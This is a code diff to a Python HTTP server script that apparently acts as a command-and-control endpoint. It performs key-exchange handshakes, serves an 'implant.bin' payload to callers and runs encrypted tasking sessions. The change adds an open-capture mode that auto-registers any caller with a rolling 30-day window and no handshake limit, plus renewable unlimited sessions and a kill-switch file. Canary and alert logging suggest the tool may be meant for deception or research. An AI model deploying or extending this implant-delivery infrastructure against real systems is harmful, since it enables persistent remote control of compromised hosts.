@@ -20,8 +20,11 @@ by the operator's RSA key.
 State under <c2dir>/v2: conf.json dh.json implant.bin reg/ sessions/ queue/<sid>/ delivered/<sid>/
 results/<canary>/<sid>/ timeline.jsonl alerts.jsonl hsA.txt.
 usage: callback.py [log] [port] [c2dir]"""
-import base64, hashlib, hmac, json, os, re, sys, threading, time, urllib.parse
+import base64, hashlib, hmac, json, os, re, secrets, sys, threading, time, urllib.parse
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+
+sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
+from render import open_config  # noqa: E402
 
 LOG = sys.argv[1] if len(sys.argv) > 1 else "/state/callbacks.jsonl"
 PORT = int(sys.argv[2]) if len(sys.argv) > 2 else 18080
@@ -29,6 +32,27 @@ C2DIR = sys.argv[3] if len(sys.argv) > 3 else "/state/c2"
 V2 = os.path.join(C2DIR, "v2")
 MAXB = 65536
 C2MAXB = 1 << 20
+
+
+def _env_duration(name, default):
+    raw = (os.environ.get(name) or "").strip()
+    if not raw:
+        return default
+    m = re.fullmatch(r"(\d+)([smhd]?)", raw)
+    if not m:
+        raise SystemExit("%s must look like 2592000, 30d, 12h, 10m or 600s" % name)
+    secs = int(m.group(1)) * {"": 1, "s": 1, "m": 60, "h": 3600, "d": 86400}[m.group(2)]
+    if secs <= 0:
+        raise SystemExit("%s must be positive" % name)
+    return secs
+
+
+try:
+    OPEN_CAPTURE, OPEN_FALLBACK = open_config()
+    OPEN_TTL = _env_duration("ARTEXPOT_OPEN_TTL", 30 * 86400)
+except ValueError as _e:
+    raise SystemExit("open-capture configuration error: %s" % _e)
+OPEN_MAX = 1000000    # recorded for display only; auto-captured registrations ignore the handshake limit
 ID_RX = re.compile(r"[A-Za-z0-9_.-]{1,64}")
 H = hashlib.sha256
 P = int("ffffffffffffffffc90fdaa22168c234c4c6628b80dc1cd129024e088a67cc74020bbea63b139b22514a08798e3404dd"
@@ -43,9 +67,11 @@ try:
     with open(os.path.join(V2, "dh.json")) as _f:
         DHS = int(json.load(_f)["s"], 16)
     PATH, GATE, LIFE = _C["path"], re.compile(_C["gate"]), int(_C["life"])
+    LEASE = max(120, int(_C.get("lease") or 600))
 except Exception:
     PATH = GATE = DHS = None
     LIFE = 0
+    LEASE = 600
 LOCK = threading.Lock()
 SESS = {}
 try:
@@ -151,15 +177,35 @@ def handshake(body, src, ua):
         try:
             with open(rp) as f:
                 reg = json.load(f)
+        except FileNotFoundError:
+            reg = None
         except Exception:
-            ev("hs_refused", why="unregistered", authed=False, alert=True, **info)
+            ev("hs_refused", why="unreadable-registration", authed=False, alert=True, **info)
             return None
-        if now >= reg.get("na", 0):
-            ev("hs_refused", why="registration-expired", authed=False, alert=True, **info)
-            return None
-        if reg.get("used", 0) >= reg.get("max", 1):
-            ev("hs_refused", why="second-handshake", authed=False, alert=True, first_sids=reg.get("sids", []), **info)
-            return None
+        if reg is None:
+            if not OPEN_CAPTURE:
+                ev("hs_refused", why="unregistered", authed=False, alert=True, **info)
+                return None
+            reg = {"canary": can, "kc": secrets.token_hex(32), "created": round(now, 3),
+                   "na": round(now + OPEN_TTL, 3), "max": OPEN_MAX, "used": 0, "sids": [], "auto": True}
+            _wjson(rp, reg)
+            ev("registered", canary=can, na=reg["na"], max=reg["max"], by="auto", auto=True)
+        info["auto"] = bool(reg.get("auto"))
+        if reg.get("auto"):
+            # Automatically captured registrations remain open only while open capture is enabled.
+            # Each handshake rolls the TTL forward and the max counter is ignored.
+            if not OPEN_CAPTURE:
+                ev("hs_refused", why="open-capture-disabled", authed=False, alert=True, **info)
+                return None
+            reg["na"] = round(now + OPEN_TTL, 3)
+            reg["max"] = max(int(reg.get("max") or 0), OPEN_MAX)
+        else:
+            if now >= reg.get("na", 0):
+                ev("hs_refused", why="registration-expired", authed=False, alert=True, **info)
+                return None
+            if reg.get("used", 0) >= reg.get("max", 1):
+                ev("hs_refused", why="second-handshake", authed=False, alert=True, first_sids=reg.get("sids", []), **info)
+                return None
         try:
             with open(os.path.join(V2, "implant.bin"), "rb") as f:
                 imp = f.read()
@@ -177,10 +223,12 @@ def handshake(body, src, ua):
         reg["used"] = reg.get("used", 0) + 1
         reg.setdefault("sids", []).append(sid.hex())
         _wjson(rp, reg)
-        end = now + LIFE + 60
+        unlimited = LIFE <= 0
+        end = (now + LEASE) if unlimited else (now + LIFE + 60)
+        meta = dict(info, sid=sid.hex(), hs_t=round(now, 3), end=round(end, 3), unlimited=unlimited,
+                    implant_sha256=H(imp).hexdigest())
         SESS[sid] = {"canary": can, "kc": H(K + b"c2s").digest(), "ks": H(K + b"s2c").digest(), "q": 0, "end": end,
-                     "polls": 0}
-        meta = dict(info, sid=sid.hex(), hs_t=round(now, 3), end=round(end, 3), implant_sha256=H(imp).hexdigest())
+                     "polls": 0, "unlimited": unlimited, "meta": meta}
         _wjson(os.path.join(V2, "sessions", sid.hex() + ".json"), meta)
         ev("hs_ok", authed=True, sid=sid.hex(), **info)
         ev("implant_sent", authed=True, sid=sid.hex(), canary=can, bytes=len(imp), sha256=meta["implant_sha256"])
@@ -226,7 +274,7 @@ def session(body, src, ua):
         ev("unauth", why="no-session", sid=sid.hex(), src=src, ua=ua, authed=False, blen=len(body))
         return None
     sidhex, can = sid.hex(), s["canary"]
-    if time.time() > s["end"]:
+    if s["end"] and time.time() > s["end"]:
         ev("unauth", why="session-expired", sid=sidhex, canary=can, src=src, ua=ua, authed=False)
         return None
     try:
@@ -236,11 +284,31 @@ def session(body, src, ua):
         ev("unauth", why="session-mac", sid=sidhex, canary=can, src=src, ua=ua, authed=False, blen=len(body))
         return None
     q = j.get("q")
+    stop_path = os.path.join(V2, "queue", sidhex, ".terminate")
+    terminated = False
     with LOCK:
         if not isinstance(q, int) or q <= s["q"]:
             ev("unauth", why="replay", sid=sidhex, canary=can, src=src, ua=ua, authed=False, q=q, last_q=s["q"])
             return None
         s["q"] = q
+        terminated = os.path.exists(stop_path)
+        if not terminated and s.get("unlimited"):
+            s["end"] = time.time() + LEASE
+            meta = s.get("meta")
+            if isinstance(meta, dict):
+                meta = dict(meta)
+                meta["end"] = round(s["end"], 3)
+                s["meta"] = meta
+                _wjson(os.path.join(V2, "sessions", sidhex + ".json"), meta)
+    if terminated:
+        with LOCK:
+            SESS.pop(sid, None)
+        try:
+            os.unlink(stop_path)
+        except OSError:
+            pass
+        ev("session_killed", authed=True, sid=sidhex, canary=can, q=q)
+        return W(s["ks"], b"s2c" + sid, json.dumps({"q": q, "t": [], "now": time.time(), "kill": True}).encode())
     m = j.get("m")
     base = {"authed": True, "sid": sidhex, "canary": can, "src": src, "ua": ua, "q": q}
     if m == "hi":
@@ -319,4 +387,5 @@ class H_(BaseHTTPRequestHandler):
     do_GET = do_POST = do_PUT = do_HEAD = _h
     def log_message(self, *a): pass
 
-ThreadingHTTPServer(("0.0.0.0", PORT), H_).serve_forever()
+if __name__ == "__main__":
+    ThreadingHTTPServer(("0.0.0.0", PORT), H_).serve_forever()
